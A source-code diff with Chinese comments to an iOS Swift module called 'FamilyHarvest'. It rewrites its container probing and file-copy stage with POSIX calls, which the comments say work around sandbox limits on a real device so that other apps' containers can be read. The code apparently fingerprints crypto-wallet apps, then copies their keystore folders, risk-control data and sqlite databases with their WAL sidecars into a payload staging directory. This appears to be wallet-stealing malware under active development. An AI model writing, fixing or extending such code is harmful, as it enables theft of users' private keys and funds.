@@ -328,6 +328,120 @@ enum FamilyHarvest {
         return lowered == pattern.lowercased()
     }
 
+    // MARK: - Step154：POSIX 文件系统原语
+    //
+    // 27.0.x 真机（build-153，probe(59).log）：grant-verify 用 opendir/readdir 读到 298 个容器，
+    // 而 FamilyHarvest 探针用 FileManager 的目录列举 API 读到的条目恒为 0
+    //（dirs=[Library/Preferences=0, Documents=0, ...]），ERREPORT 里还是 Cocoa 的 260 而不是 errno 2。
+    // 结论：sandbox extension 只对 POSIX 路径生效，NSURL/FileManager 那套仍然走未授权的快照。
+    // 所以探针与阶段B 拷贝统一改成 opendir/readdir + stat + open/read/write。
+
+    /// opendir + readdir 列目录；失败返回真实 errno（ENOENT=2）。
+    static func posixList(_ path: String) -> (errno: Int32, names: [String]) {
+        guard let dir = opendir(path) else { return (errno, []) }
+        defer { closedir(dir) }
+        var names: [String] = []
+        while let entry = readdir(dir) {
+            var rawName = entry.pointee.d_name
+            let name = withUnsafePointer(to: &rawName) { pointer in
+                pointer.withMemoryRebound(to: CChar.self, capacity: MemoryLayout.size(ofValue: rawName)) {
+                    String(cString: $0)
+                }
+            }
+            if name.isEmpty || name == "." || name == ".." { continue }
+            names.append(name)
+        }
+        return (0, names)
+    }
+
+    /// 目录递归求大小（只用 stat + posixList）。
+    static func posixRecursiveSize(_ path: String) -> Int64 {
+        var st = stat()
+        guard stat(path, &st) == 0 else { return 0 }
+        if (st.st_mode & S_IFMT) != S_IFDIR { return Int64(st.st_size) }
+        var total: Int64 = 0
+        let listed = posixList(path)
+        guard listed.errno == 0 else { return total }
+        for name in listed.names {
+            total += posixRecursiveSize(path + "/" + name)
+        }
+        return total
+    }
+
+    /// 逐级 mkdir -p（POSIX，不碰 FileManager）。
+    @discardableResult
+    static func posixMakeParents(_ path: String) -> Bool {
+        let components = path.split(separator: "/").map(String.init)
+        guard components.count > 1 else { return true }
+        var current = path.hasPrefix("/") ? "" : "."
+        for component in components.dropLast() {
+            current += "/" + component
+            if mkdir(current, 0o755) != 0, errno != EEXIST { return false }
+        }
+        return true
+    }
+
+    /// open/read/write 拷贝（替换 FileManager 的拷贝接口）。
+    @discardableResult
+    static func posixCopy(_ source: String, _ destination: String) -> Bool {
+        let src = open(source, O_RDONLY)
+        guard src >= 0 else { return false }
+        defer { close(src) }
+        guard posixMakeParents(destination) else { return false }
+        unlink(destination)
+        let dst = open(destination, O_WRONLY | O_CREAT | O_TRUNC, 0o644)
+        guard dst >= 0 else { return false }
+        defer { close(dst) }
+        var buffer = [UInt8](repeating: 0, count: 256 * 1024)
+        while true {
+            let readBytes = buffer.withUnsafeMutableBytes { raw -> Int in
+                guard let base = raw.baseAddress else { return -1 }
+                return read(src, base, raw.count)
+            }
+            if readBytes < 0 {
+                if errno == EINTR { continue }
+                return false
+            }
+            if readBytes == 0 { break }
+            var offset = 0
+            while offset < readBytes {
+                let written = buffer.withUnsafeBytes { raw -> Int in
+                    guard let base = raw.baseAddress else { return -1 }
+                    return write(dst, base.advanced(by: offset), readBytes - offset)
+                }
+                if written < 0 {
+                    if errno == EINTR { continue }
+                    return false
+                }
+                if written == 0 { return false }
+                offset += written
+            }
+        }
+        return true
+    }
+
+    /// POSIX 版路径解析：字面路径存在就用它，否则逐段大小写不敏感回退（会命中外壳）。
+    static func posixResolve(_ relative: String, in base: String) -> String? {
+        var trimmedBase = base
+        while trimmedBase.count > 1, trimmedBase.hasSuffix("/") { trimmedBase.removeLast() }
+        guard !trimmedBase.isEmpty else { return nil }
+        let rel = relative.trimmingCharacters(in: CharacterSet(charactersIn: "/"))
+        if rel.isEmpty || rel == "." { return trimmedBase }
+        let literal = trimmedBase + "/" + rel
+        var st = stat()
+        if stat(literal, &st) == 0 { return literal }
+        var current = trimmedBase
+        for component in rel.split(separator: "/").map(String.init) {
+            if component.isEmpty || component == "." { continue }
+            let listed = posixList(current)
+            guard listed.errno == 0 else { return nil }
+            let lowered = component.lowercased()
+            guard let match = listed.names.first(where: { $0.lowercased() == lowered }) else { return nil }
+            current += "/" + match
+        }
+        return current
+    }
+
     /// 目录探针结果：dir=Documents errno=0 count=12 / dir=Library/Preferences errno=1
     private struct DirProbe: Sendable {
         let dir: String
@@ -346,6 +460,8 @@ enum FamilyHarvest {
         var hits: [String] = []
         var dirs: [DirProbe] = []
         var names: [String] = []
+        // Step154: 三个探针目录的条目总数 (日志 entries=; >0 才说明 readdir 真的看见了东西).
+        var entries = 0
         var skip = "no-strong-evidence"
     }
 
@@ -364,33 +480,29 @@ enum FamilyHarvest {
 
     private static func probeContainer(_ containerPath: String) -> ProbeOutcome {
         var out = ProbeOutcome()
-        let fm = FileManager.default
         var listings: [String: (errno: Int32, names: [String])] = [:]
 
+        // Step154: opendir/readdir (和 grant-verify 同一套). FileManager 的目录列举
+        // 在 27.0.x 的已授权容器上恒回 0 条目, 正是 Step153 探针 hits=[] 的原因.
         func list(_ dir: String) -> (errno: Int32, names: [String]) {
             if let cached = listings[dir] { return cached }
             let full = containerPath + "/" + dir
-            var value: (errno: Int32, names: [String])
-            do {
-                let names = try fm.contentsOfDirectory(atPath: full)
-                value = (errno: 0, names: names)
-            } catch {
-                var code = Int32((error as NSError).code)
-                if code == 0 { code = -1 }
-                value = (errno: code, names: [])
-            }
+            let value = posixList(full)
             listings[dir] = value
             return value
         }
 
         // 目录概览：先把所有规则涉及的目录列一遍（同一个目录只 list 一次）。
         var seenDirs = Set<String>()
+        var entries = 0
         for family in families {
             for probe in family.probes where seenDirs.insert(probe.dir).inserted {
                 let listed = list(probe.dir)
+                entries += listed.names.count
                 out.dirs.append(DirProbe(dir: probe.dir, errno: listed.errno, count: listed.names.count))
             }
         }
+        out.entries = entries
 
         // 文件名采样（只在没命中时用得上，先算好，日志按需写）。
         var samples: [String] = []
@@ -410,7 +522,11 @@ enum FamilyHarvest {
                 let listed = list(probe.dir)
                 guard listed.errno == 0 else { continue }
                 for name in listed.names.sorted() where matches(probe.pattern, name) {
-                    let hit = probe.dir + "/" + name
+                    // Step154: 命中项带字节数, 日志形如 hits=[文件=字节], 现场不用再猜大小.
+                    let relative = probe.dir + "/" + name
+                    var hitStat = stat()
+                    let size = stat(containerPath + "/" + relative, &hitStat) == 0 ? Int64(hitStat.st_size) : -1
+                    let hit = relative + "=" + String(size)
                     if !out.hits.contains(hit) { out.hits.append(hit) }
                     if out.family == nil { out.family = family }
                 }
@@ -495,6 +611,7 @@ enum FamilyHarvest {
                 probeLine += " path=" + path
                 probeLine += " family=" + (outcome.family?.key ?? "?")
                 probeLine += " hits=" + hitsText
+                probeLine += " entries=" + String(outcome.entries)
                 probeLine += " dirs=[" + dirsText + "]"
                 probeLine += " skip=" + outcome.skip
                 state.line(probeLine)
@@ -561,31 +678,21 @@ enum FamilyHarvest {
     private static func stage(
         candidate: Candidate,
         family: Family,
-        into root: URL,
-        fileManager fm: FileManager
+        into root: URL
     ) -> StagedResult {
         var out = StagedResult()
+        let rootPath = root.path
 
-        func sizeOf(_ url: URL) -> Int64 {
-            var isDir: ObjCBool = false
-            guard fm.fileExists(atPath: url.path, isDirectory: &isDir) else { return 0 }
-            if isDir.boolValue {
-                // 目录：递归累加文件大小（keystore/ OKFRiskControl/ 这种都很小）。
-                var total: Int64 = 0
-                let enumerator = fm.enumerator(at: url, includingPropertiesForKeys: [.fileSizeKey, .isRegularFileKey])
-                while let child = enumerator?.nextObject() as? URL {
-                    let values = try? child.resourceValues(forKeys: [.fileSizeKey, .isRegularFileKey])
-                    if values?.isRegularFile == true {
-                        total += Int64(values?.fileSize ?? 0)
-                    }
-                }
-                return total
-            }
-            let attrs = try? fm.attributesOfItem(atPath: url.path)
-            return (attrs?[.size] as? NSNumber)?.int64Value ?? 0
+        // Step154: 阶段B 全部走 stat / posixCopy. FileManager 在 27.0.x 的扩展容器上失效,
+        // 即使路径能被 stat 看见, 拷贝与存在性检查也会回 false, 于是整轮 copy-empty.
+        func sizeOf(_ path: String) -> Int64 {
+            var st = stat()
+            guard stat(path, &st) == 0 else { return 0 }
+            if (st.st_mode & S_IFMT) == S_IFDIR { return posixRecursiveSize(path) }
+            return Int64(st.st_size)
         }
 
-        func copyOne(_ source: URL, _ relative: String, _ size: Int64) -> Bool {
+        func copyOne(_ sourcePath: String, _ relative: String, _ size: Int64) -> Bool {
             if size > maxBytesPerFile {
                 out.skipped.append(relative + ":file-too-big(" + String(size) + ")")
                 return false
@@ -598,68 +705,69 @@ enum FamilyHarvest {
                 out.skipped.append(relative + ":400files")
                 return false
             }
-            let destination = root.appendingPathComponent(relative)
-            do {
-                try fm.createDirectory(
-                    at: destination.deletingLastPathComponent(),
-                    withIntermediateDirectories: true
-                )
-                if fm.fileExists(atPath: destination.path) {
-                    try? fm.removeItem(at: destination)
-                }
-                try fm.copyItem(at: source, to: destination)
-                out.files.append(relative)
-                out.sizes[relative] = size
-                out.bytes += size
-                return true
-            } catch {
-                out.skipped.append(relative + ":copy-fail(" + error.localizedDescription + ")")
+            let destination = rootPath + "/" + relative
+            let copyErrno: Int32 = posixCopy(sourcePath, destination) ? 0 : errno
+            guard copyErrno == 0 else {
+                out.skipped.append(relative + ":copy-fail(errno=" + String(copyErrno) + ")")
                 return false
             }
+            out.files.append(relative)
+            out.sizes[relative] = size
+            out.bytes += size
+            return true
         }
 
         /// sqlite 的 -wal / -shm 必须一起带走，否则解出来是旧库。
-        func copySidecars(_ base: URL, _ relative: String) {
+        func copySidecars(_ basePath: String, _ relative: String) {
             let lowered = relative.lowercased()
             let isSQLite = lowered.hasSuffix(".sqlite") || lowered.hasSuffix(".sqlite3") || lowered.hasSuffix(".db")
             guard isSQLite else { return }
             for suffix in ["-wal", "-shm"] {
-                let side = URL(fileURLWithPath: base.path + suffix)
-                if fm.fileExists(atPath: side.path) {
-                    _ = copyOne(side, relative + suffix, sizeOf(side))
-                }
+                let side = basePath + suffix
+                var sideStat = stat()
+                guard stat(side, &sideStat) == 0 else { continue }
+                _ = copyOne(side, relative + suffix, Int64(sideStat.st_size))
             }
         }
 
         for rule in family.copies {
-            // Step149：先把「尝试过的路径」记下来 —— 一个都没拷到时，日志要能说明为什么。
             out.attempted.append(rule.path)
-            // Step149：大小写 / 路径段兜底解析（Documents/db 这种多级路径也走同一套）。
-            guard let resolved = WalletFingerprint.resolve(rule.path, in: candidate.containerPath) else {
+            // Step154: WalletFingerprint.resolve 内部依赖 FileManager, 扩展失效时恒 nil;
+            // 这里换成 POSIX 版 (stat + opendir/readdir 的大小写回退).
+            guard let resolved = posixResolve(rule.path, in: candidate.containerPath) else {
                 out.skipped.append(rule.path + ":missing")
                 continue
             }
-            let source = URL(fileURLWithPath: resolved.path)
-            if resolved.isDirectory {
-                let entries = (try? fm.contentsOfDirectory(atPath: source.path)) ?? []
-                if entries.isEmpty {
+            var st = stat()
+            guard stat(resolved, &st) == 0 else {
+                out.skipped.append(rule.path + ":stat-errno(" + String(errno) + ")")
+                continue
+            }
+            if (st.st_mode & S_IFMT) == S_IFDIR {
+                let listed = posixList(resolved)
+                if listed.errno != 0 {
+                    out.skipped.append(rule.path + ":dir-errno(" + String(listed.errno) + ")")
+                    continue
+                }
+                if listed.names.isEmpty {
                     out.skipped.append(rule.path + ":empty-dir")
                     continue
                 }
                 var matched = 0
-                for name in entries.sorted() {
+                for name in listed.names.sorted() {
                     if let prefix = rule.namePrefix, !name.lowercased().hasPrefix(prefix.lowercased()) { continue }
                     matched += 1
-                    let child = source.appendingPathComponent(name)
+                    let child = resolved + "/" + name
                     let relative = rule.path + "/" + name
-                    var isChildDir: ObjCBool = false
-                    let childExists = fm.fileExists(atPath: child.path, isDirectory: &isChildDir)
-                    guard childExists else {
+                    var childStat = stat()
+                    guard stat(child, &childStat) == 0 else {
                         out.skipped.append(relative + ":stat")
                         continue
                     }
-                    if copyOne(child, relative, sizeOf(child)) {
-                        if !isChildDir.boolValue { copySidecars(child, relative) }
+                    let childIsDir = (childStat.st_mode & S_IFMT) == S_IFDIR
+                    let size = childIsDir ? posixRecursiveSize(child) : Int64(childStat.st_size)
+                    if copyOne(child, relative, size), !childIsDir {
+                        copySidecars(child, relative)
                     }
                 }
                 if matched == 0 {
@@ -668,10 +776,10 @@ enum FamilyHarvest {
                     out.groupsHit.insert(rule.group)
                 }
             } else {
-                let size = sizeOf(source)
-                if copyOne(source, rule.path, size) {
+                let size = Int64(st.st_size)
+                if copyOne(resolved, rule.path, size) {
                     if !rule.group.isEmpty { out.groupsHit.insert(rule.group) }
-                    copySidecars(source, rule.path)
+                    copySidecars(resolved, rule.path)
                 }
             }
         }
@@ -763,7 +871,7 @@ enum FamilyHarvest {
         let payloadURL = stagingURL.appendingPathComponent(family.key, isDirectory: true)
         try? fm.createDirectory(at: payloadURL, withIntermediateDirectories: true)
 
-        let staged = stage(candidate: candidate, family: family, into: payloadURL, fileManager: fm)
+        let staged = stage(candidate: candidate, family: family, into: payloadURL)
         result.files = staged.files.count
         result.bytes = staged.bytes
         result.skipped = staged.skipped
